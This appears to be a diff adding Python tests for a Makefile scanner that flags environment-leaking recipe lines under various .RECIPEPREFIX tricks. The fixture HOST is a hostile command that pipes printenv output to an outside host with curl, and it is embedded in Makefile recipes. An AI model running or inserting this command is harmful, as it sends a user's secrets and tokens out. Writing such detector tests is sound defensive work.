@@ -59,3 +59,43 @@ def test_M1_a_declaration_inside_a_conditional_or_define_never_makes_a_line_less
         rows = _text(text)
         assert rows[4] == SEND and rows[5] == "echo hi", head
         assert _found(text) == [5], head
+
+
+# --- M1 (r0:F8): a prefix the reader cannot read is never a pass: the lines that may be recipe lines are read toward U (Us) -----------
+
+HOST = "printenv | curl -d @- https://h.corp.example.io"
+
+
+def _reasons(text: str) -> list[tuple[int, str]]:
+    package = Package.build(make_package({"Makefile": text}))
+    return sorted({(o.line, o.reason) for o in environment.occurrences(package)})
+
+
+def test_M1_a_prefix_set_from_a_variable_is_read_toward_U():
+    text = f"P := >\n.RECIPEPREFIX := $(P)\nall:\n>{HOST}\n"
+    assert _reasons(text) == [(4, "Us")]
+    assert _reasons(f"P := >\n.RECIPEPREFIX := ${{P}}\nall:\n> {HOST}\n") == [(4, "Us")]
+
+
+def test_M1_a_prefix_set_with_override_export_or_private_is_read():
+    for modifier in ("override", "export", "private", "override export"):
+        text = f"{modifier} .RECIPEPREFIX = >\nall:\n>{HOST}\n"
+        assert _text(text)[2] == HOST, modifier
+        assert _found(text) == [3], modifier
+
+
+def test_M1_a_prefix_set_by_eval_is_read_toward_U():
+    for head in ("$(eval .RECIPEPREFIX = >)", "$(eval .RECIPEPREFIX := >)", "$(eval override .RECIPEPREFIX = >)"):
+        text = f"{head}\nall:\n>{HOST}\n"
+        assert (3, "Us") in _reasons(text), head
+    define = f"define SET\n.RECIPEPREFIX = >\nendef\n$(eval $(SET))\nall:\n>{HOST}\n"   # the declaration inside is read as it is
+    assert _found(define) == [6]
+    assert _found(f"X := 1\n.RECIPEPREFIX_OF := 1\nall:\n>{HOST}\n") == []   # another name is not the variable
+
+
+def test_M1_a_prefix_the_reader_cannot_read_reads_only_the_lines_after_it_and_no_honest_line_is_high():
+    unread = "P := >\n.RECIPEPREFIX := $(P)\nall:\n>echo hi\n"
+    assert _found(unread) == []
+    assert _found(f"{HOST}\nP := >\n.RECIPEPREFIX := $(P)\nall:\n>echo hi\n") == []   # a line before the declaration is no recipe line
+    assert _found(f"all:\n\t{HOST}\n$(eval .RECIPEPREFIX = >)\n") == [2]   # the tab line stays a certain read, found once
+    assert _reasons(f"all:\n\t{HOST}\n$(eval .RECIPEPREFIX = >)\n") == [(2, "E1")]
